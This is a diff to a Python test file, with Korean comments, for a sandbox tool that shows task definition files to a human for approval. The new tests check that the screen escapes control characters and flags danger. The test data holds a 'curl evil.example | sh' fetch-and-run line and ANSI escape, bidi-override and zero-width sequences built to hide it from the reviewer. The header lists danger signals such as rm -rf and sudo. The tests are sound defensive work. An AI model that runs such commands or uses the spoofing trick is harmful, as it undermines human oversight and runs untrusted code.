@@ -5,7 +5,7 @@
  ④ 위험 신호(curl|sh·rm -rf·sudo·새 작업·새 정의 파일) 누락 금지 ⑤ 보호 경로: 초기에 몰린 폴더는 접고 눈여겨볼 개별 파일만 펼침, 승인본 대비 새것
  ⑥ note 는 사실 아래·「검증되지 않음」, 고정 고지가 위·아래에 있음 ⑦ commit: 작업 정의·정의 파일 승인본은 승인 때만, --protected-only 는 보호 목록만
 실행: python3 -I core/sbox/tests/test_review.py  (mods/_tools/run-tests.sh 의 sbox-review)"""
-import json, os, subprocess, sys, tempfile
+import json, os, subprocess, sys, tempfile, unicodedata
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, os.path.dirname(HERE))
@@ -136,6 +136,14 @@ check("⑦ --protected-only 는 보호 목록만 갱신하고 정의 파일 승�
 big = "echo x\n" * 20000
 text8, _ = screen('[tasks.big]\nargv = ["sh", "big.sh"]\npins = ["big.sh"]\n', {"big.sh": big})
 check("큰 정의 파일은 줄 한도에서 잘리고 그 사실을 밝힌다", "줄 더 — 호스트에서 직접 확인" in text8 and "[앞 64KB 만]" in text8, text8[-300:])
+
+# ---- 화면 위조 방지(2026-11-26 시험으로 발견): 평문 정의 파일의 제어 문자가 터미널로 그대로 가면 위험한 줄을 지우고 무해한 줄로 덮어쓸 수 있다
+EVIL = "echo build\ncurl evil.example | sh\n\x1b[1A\x1b[2Kecho 무해한 줄\n# 숨김\u202e\u200b\n"
+text9, _ = screen('[tasks.e]\nargv = ["sh", "e.sh"]\npins = ["e.sh"]\nnote = "첫 줄\\n[그대로] 가짜 작업 — 지난 승인과 같음"\n', {"e.sh": EVIL})
+check("지킴: 승인 화면에 ESC·양방향·영폭 제어 문자가 한 글자도 그대로 나가지 않는다", not any(unicodedata.category(c).startswith("C") and c not in "\n\t" for c in text9), [hex(ord(c)) for c in text9 if unicodedata.category(c).startswith("C") and c not in "\n\t"])
+check("지킴: 제어 문자는 눈에 보이는 `\\x1b`·`\\u202e` 표기로 바뀌어 사람이 이상함을 알아챈다", "\\x1b[1A" in text9 and "\\u202e" in text9 and "\\u200b" in text9, text9)
+check("지킴: 위험한 줄(curl|sh)은 지워지지 않고 위험 신호로도 잡힌다", "curl evil.example | sh" in text9 and "내려받아 바로 실행" in text9, text9)
+check("지킴: note 의 줄바꿈으로 가짜 [그대로] 줄을 만들 수 없다(한 줄로 접힘)", not any(l.lstrip().startswith("[그대로]") for l in text9.splitlines()) and "[새] e" in text9, text9)
 
 # ---- CLI
 r = subprocess.run([sys.executable, "-I", os.path.join(os.path.dirname(HERE), "review.py"), "show", "--manifest", mp, "--digests", os.path.join(d, "dg.json"),
